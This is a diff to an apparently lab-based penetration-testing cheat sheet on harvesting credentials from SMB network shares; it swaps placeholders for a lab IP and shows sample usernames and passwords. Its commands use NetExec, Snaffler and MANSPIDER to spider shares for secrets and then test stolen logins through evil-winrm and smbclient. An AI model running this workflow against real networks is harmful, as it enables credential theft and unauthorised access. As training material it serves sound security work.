@@ -24,13 +24,13 @@ Systematically discover and extract credentials stored in shared network resourc
 
 ```bash
 # Enumerate accessible shares and permissions
-netexec smb <TARGET_IP> -u <username> -p <password> --shares
+netexec smb 172.16.5.25 -u forend -p Klmcargo2 --shares
 
 # Snaffler (Windows): Automated domain share scanning
 Snaffler.exe -s -o results.txt
 
 # MANSPIDER (Linux): Docker-based content searching
-docker run --rm -v ./loot:/root/.manspider blacklanternsecurity/manspider <TARGET_IP> -c 'password' -u 'user' -p 'pass'
+docker run --rm -v ./loot:/root/.manspider blacklanternsecurity/manspider 172.16.5.25 -c 'password' -u 'user' -p 'pass'
 ```
 
 ## Manual
@@ -132,19 +132,19 @@ Invoke-HuntSMBShares -Threads 100 -OutputDirectory C:\temp\hunt_results
 ### EXPLOIT (NetExec Spider)
 ```bash
 # Step 1: Verify share access
-netexec smb <TARGET_IP> -u mendres -p 'Inlanefreight2025!' --shares
+netexec smb 172.16.5.25 -u mendres -p 'Inlanefreight2025!' --shares
 
 # Step 2: Spider specific share for content patterns
-netexec smb <TARGET_IP> -u mendres -p 'Inlanefreight2025!' --spider IT --content --pattern "password|secret|key"
+netexec smb 172.16.5.25 -u mendres -p 'Inlanefreight2025!' --spider IT --content --pattern "password|secret|key"
 
 # Step 3: Search by file extension with regex
-netexec smb <TARGET_IP> -u mendres -p 'Inlanefreight2025!' --spider IT --regex --pattern "password\s*=\s*['\"][^'\"]+['\"]"
+netexec smb 172.16.5.25 -u mendres -p 'Inlanefreight2025!' --spider IT --regex --pattern "password\s*=\s*['\"][^'\"]+['\"]"
 ```
 
 ### EXPLOIT (MANSPIDER)
 ```bash
 # Search for multiple patterns across specific shares
-docker run --rm -v ./loot:/root/.manspider blacklanternsecurity/manspider <TARGET_IP> \
+docker run --rm -v ./loot:/root/.manspider blacklanternsecurity/manspider 172.16.5.25 \
     -s 'IT,Finance,HR' -c 'password|secret|key|token' -u 'mendres' -p 'Inlanefreight2025!' -t 20
 ```
 
@@ -203,10 +203,10 @@ After discovering potential credentials, **validate them immediately** to confir
 
 ```bash
 # Validate via NetExec
-netexec smb <TARGET_IP> -u jbader -p 'ILovePower333###'
+netexec smb 172.16.5.25 -u jbader -p 'ILovePower333###'
 
 # Validate via Evil-WinRM
-evil-winrm -i <TARGET_IP> -u jbader -p 'ILovePower333###'
+evil-winrm -i 172.16.5.25 -u jbader -p 'ILovePower333###'
 
 # Validate via SMB Client
 smbclient //TARGET_IP/HR -U jbader%'ILovePower333###'
@@ -241,7 +241,7 @@ sudo umount /mnt/target_share
 ```text
 NETWORK SHARE HUNTING WORKFLOW
 │
-├── 1. Enumerate: netexec smb <IP> -u user -p pass --shares
+├── 1. Enumerate: netexec smb 172.16.5.25 -u user -p pass --shares
 ├── 2. Prioritize: Focus on IT, Admin, Backup, SYSVOL, NETLOGON
 ├── 3. Automate: Run Snaffler (Win) or MANSPIDER/NetExec (Linux)
 ├── 4. Refine: Manual PowerShell search for "DOMAIN\" patterns
@@ -255,12 +255,12 @@ NETWORK SHARE HUNTING WORKFLOW
 
 | Goal | Command |
 |---|---|
-| Enumerate Shares | `netexec smb <IP> -u user -p pass --shares` |
+| Enumerate Shares | `netexec smb 172.16.5.25 -u user -p pass --shares` |
 | Snaffler Basic Scan | `Snaffler.exe -s -o results.txt` |
 | PowerHuntShares | `Invoke-HuntSMBShares -Threads 100 -OutputDirectory C:\temp` |
-| NetExec Spider | `netexec smb <IP> -u user -p pass --spider SHARE --content --pattern "password"` |
-| MANSPIDER | `docker run --rm -v ./loot:/root/.manspider blacklanternsecurity/manspider <IP> -c 'password' -u 'user' -p 'pass'` |
-| PS Domain Pattern Search | `Get-ChildItem -Recurse -Include *.* \\<IP>\IT \| Select-String -Pattern "DOMAIN\\"` |
+| NetExec Spider | `netexec smb 172.16.5.25 -u user -p pass --spider SHARE --content --pattern "password"` |
+| MANSPIDER | `docker run --rm -v ./loot:/root/.manspider blacklanternsecurity/manspider 172.16.5.25 -c 'password' -u 'user' -p 'pass'` |
+| PS Domain Pattern Search | `Get-ChildItem -Recurse -Include *.* \\172.16.5.25\IT \| Select-String -Pattern "DOMAIN\\"` |
 | Mount SMB Share (Linux) | `sudo mount -t cifs //IP/SHARE /mnt -o user=X,pass=Y` |
 | Grep Mounted Share | `find /mnt -type f -name "*.txt" -exec grep -i "password" {} +` |
 
